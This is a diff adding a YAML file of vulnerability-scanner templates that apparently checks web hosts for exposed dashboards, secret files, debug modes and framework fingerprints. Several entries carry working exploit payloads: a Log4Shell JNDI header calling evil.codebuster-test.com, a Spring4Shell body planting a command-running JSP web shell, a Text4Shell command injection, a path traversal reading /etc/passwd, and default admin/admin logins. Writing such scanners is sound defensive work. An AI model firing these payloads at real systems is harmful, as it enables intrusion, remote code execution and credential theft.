@@ -1,0 +1,487 @@
+templates:
+- id: TEMP-GRAFANA
+  name: Grafana Dashboard Exposed
+  severity: HIGH
+  cwe: CWE-200
+  owasp: A05:2021-Security Misconfiguration
+  cve: null
+  tags:
+  - panel
+  - exposure
+  - grafana
+  requests:
+  - method: GET
+    path: /
+    headers: {}
+    body: null
+    matchers:
+    - type: word
+      part: body
+      words:
+      - grafana
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-KIBANA
+  name: Kibana Exposed
+  severity: HIGH
+  cwe: CWE-200
+  tags:
+  - panel
+  - exposure
+  - kibana
+  requests:
+  - method: GET
+    path: /app/kibana
+    matchers:
+    - type: word
+      part: body
+      words:
+      - kibana
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-ELASTICSEARCH
+  name: Elasticsearch Exposed
+  severity: HIGH
+  cwe: CWE-200
+  tags:
+  - panel
+  - exposure
+  - elasticsearch
+  requests:
+  - method: GET
+    path: /_cat/indices
+    matchers:
+    - type: regex
+      part: body
+      pattern: green|yellow|red
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-JENKINS
+  name: Jenkins Exposed
+  severity: HIGH
+  cwe: CWE-200
+  tags:
+  - panel
+  - exposure
+  - jenkins
+  requests:
+  - method: GET
+    path: /
+    matchers:
+    - type: regex
+      part: body
+      pattern: Jenkins|hudson
+    - type: status
+      part: status
+      values:
+      - 200
+      - 403
+- id: TEMP-PROMETHEUS
+  name: Prometheus Metrics Exposed
+  severity: MEDIUM
+  cwe: CWE-200
+  tags:
+  - panel
+  - exposure
+  - prometheus
+  requests:
+  - method: GET
+    path: /metrics
+    matchers:
+    - type: word
+      part: body
+      words:
+      - '# HELP'
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-JUPYTER
+  name: Jupyter Notebook Exposed
+  severity: HIGH
+  cwe: CWE-200
+  tags:
+  - panel
+  - exposure
+  - jupyter
+  requests:
+  - method: GET
+    path: /tree
+    matchers:
+    - type: regex
+      part: body
+      pattern: jupyter|notebook
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-LOG4SHELL
+  name: CVE-2021-44228 Log4Shell
+  severity: CRITICAL
+  cwe: CWE-502
+  cve: CVE-2021-44228
+  tags:
+  - cve
+  - rce
+  - log4j
+  requests:
+  - method: GET
+    path: /
+    headers:
+      X-Api-Version: ${jndi:ldap://evil.codebuster-test.com/a}
+    matchers:
+    - type: word
+      part: headers
+      words:
+      - evil.codebuster-test.com
+- id: TEMP-SPRING4SHELL
+  name: CVE-2022-22965 Spring4Shell
+  severity: CRITICAL
+  cwe: CWE-94
+  cve: CVE-2022-22965
+  tags:
+  - cve
+  - rce
+  - spring
+  requests:
+  - method: POST
+    path: /
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di%20if%28%22j%22.equals%28request.getParameter%28%22pwd%22%29%29%29%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime%28%29.exec%28request.getParameter%28%22cmd%22%29%29.getInputStream%28%29%3B%20int%20a%20%3D%20-1%3B%20byte%5B%5D%20b%20%3D%20new%20byte%5B2048%5D%3B%20while%28%28a%3Din.read%28b%29%29%3D%3D-1%29%7B%20out.println%28new%20String%28b%29%29%3B%20%7D%20%7D%20%25%7Bsuffix%7Di&class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp
+    matchers:
+    - type: status
+      part: status
+      values:
+      - 200
+      - 500
+- id: TEMP-TEXT4SHELL
+  name: CVE-2022-42889 Text4Shell
+  severity: CRITICAL
+  cwe: CWE-94
+  cve: CVE-2022-42889
+  tags:
+  - cve
+  - rce
+  requests:
+  - method: GET
+    path: /?search=${script:javascript:java.lang.Runtime.getRuntime().exec('touch
+      /tmp/text4shell')}
+    matchers:
+    - type: status
+      part: status
+      values:
+      - 200
+      - 500
+- id: TEMP-APACHE-TRAVERSAL
+  name: CVE-2021-41773 Apache Path Traversal
+  severity: CRITICAL
+  cwe: CWE-22
+  cve: CVE-2021-41773
+  tags:
+  - cve
+  - lfi
+  requests:
+  - method: GET
+    path: /cgi-bin/.%2e/%2e%2e/etc/passwd
+    matchers:
+    - type: word
+      part: body
+      words:
+      - 'root:x:'
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-HTTP-TRACE
+  name: HTTP TRACE Method Enabled
+  severity: MEDIUM
+  cwe: CWE-200
+  tags:
+  - misconfig
+  - http
+  requests:
+  - method: TRACE
+    path: /
+    matchers:
+    - type: word
+      part: body
+      words:
+      - TRACE
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-GIT-EXPOSED
+  name: Git Repository Exposed
+  severity: CRITICAL
+  cwe: CWE-200
+  tags:
+  - exposure
+  - git
+  requests:
+  - method: GET
+    path: /.git/config
+    matchers:
+    - type: regex
+      part: body
+      pattern: \[core\]|\[remote
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-ENV-EXPOSED
+  name: .env File Exposed
+  severity: CRITICAL
+  cwe: CWE-200
+  tags:
+  - exposure
+  - secrets
+  requests:
+  - method: GET
+    path: /.env
+    matchers:
+    - type: regex
+      part: body
+      pattern: APP_KEY|DB_PASSWORD|SECRET
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-PHPINFO
+  name: phpinfo() Exposed
+  severity: MEDIUM
+  cwe: CWE-200
+  tags:
+  - exposure
+  - php
+  requests:
+  - method: GET
+    path: /phpinfo.php
+    matchers:
+    - type: word
+      part: body
+      words:
+      - phpinfo()
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-DJANGO-DEBUG
+  name: Django Debug Mode Enabled
+  severity: HIGH
+  cwe: CWE-489
+  tags:
+  - misconfig
+  - django
+  requests:
+  - method: GET
+    path: /nonexistent-page-12345
+    matchers:
+    - type: word
+      part: body
+      words:
+      - Django
+    - type: status
+      part: status
+      values:
+      - 404
+- id: TEMP-FLASK-DEBUGGER
+  name: Flask Debugger Exposed
+  severity: CRITICAL
+  cwe: CWE-489
+  tags:
+  - misconfig
+  - flask
+  requests:
+  - method: GET
+    path: /console
+    matchers:
+    - type: regex
+      part: body
+      pattern: Werkzeug|Interactive Console
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-GRAPHQL-INTROSPECTION
+  name: GraphQL Introspection Enabled
+  severity: MEDIUM
+  cwe: CWE-200
+  tags:
+  - misconfig
+  - graphql
+  requests:
+  - method: POST
+    path: /graphql
+    headers:
+      Content-Type: application/json
+    body: '{"query": "{ __schema { queryType { name } } }"}'
+    matchers:
+    - type: word
+      part: body
+      words:
+      - queryType
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-JENKINS-DEFAULT
+  name: Jenkins Default Credentials
+  severity: CRITICAL
+  cwe: CWE-521
+  tags:
+  - default-creds
+  - auth
+  - jenkins
+  requests:
+  - method: POST
+    path: /j_spring_security_check
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: j_username=admin&j_password=admin
+    matchers:
+    - type: word
+      part: body
+      words:
+      - Dashboard
+      - Manage Jenkins
+    - type: contains_not
+      part: body
+      words:
+      - Invalid username
+- id: TEMP-GRAFANA-DEFAULT
+  name: Grafana Default Credentials
+  severity: CRITICAL
+  cwe: CWE-521
+  tags:
+  - default-creds
+  - auth
+  - grafana
+  requests:
+  - method: POST
+    path: /login
+    headers:
+      Content-Type: application/json
+    body: '{"user":"admin","password":"admin"}'
+    matchers:
+    - type: regex
+      part: body
+      pattern: token|logged
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-WORDPRESS
+  name: WordPress Detected
+  severity: INFO
+  tags:
+  - tech
+  - wordpress
+  requests:
+  - method: GET
+    path: /wp-login.php
+    matchers:
+    - type: word
+      part: body
+      words:
+      - WordPress
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-DRUPAL
+  name: Drupal Detected
+  severity: INFO
+  tags:
+  - tech
+  - drupal
+  requests:
+  - method: GET
+    path: /
+    matchers:
+    - type: regex
+      part: body
+      pattern: Drupal|sites/default
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-LARAVEL
+  name: Laravel Detected
+  severity: INFO
+  tags:
+  - tech
+  - laravel
+  requests:
+  - method: GET
+    path: /
+    matchers:
+    - type: regex
+      part: headers
+      pattern: laravel_session|XSRF-TOKEN
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-DJANGO-TECH
+  name: Django Detected
+  severity: INFO
+  tags:
+  - tech
+  - django
+  requests:
+  - method: GET
+    path: /
+    matchers:
+    - type: word
+      part: body
+      words:
+      - csrfmiddlewaretoken
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-SWAGGER
+  name: Swagger Documentation Exposed
+  severity: MEDIUM
+  cwe: CWE-200
+  tags:
+  - exposure
+  - api
+  requests:
+  - method: GET
+    path: /swagger-ui.html
+    matchers:
+    - type: word
+      part: body
+      words:
+      - swagger
+    - type: status
+      part: status
+      values:
+      - 200
+- id: TEMP-NPMRC
+  name: .npmrc File Exposed
+  severity: HIGH
+  cwe: CWE-200
+  tags:
+  - exposure
+  - secrets
+  requests:
+  - method: GET
+    path: /.npmrc
+    matchers:
+    - type: regex
+      part: body
+      pattern: _authToken|registry
+    - type: status
+      part: status
+      values:
+      - 200
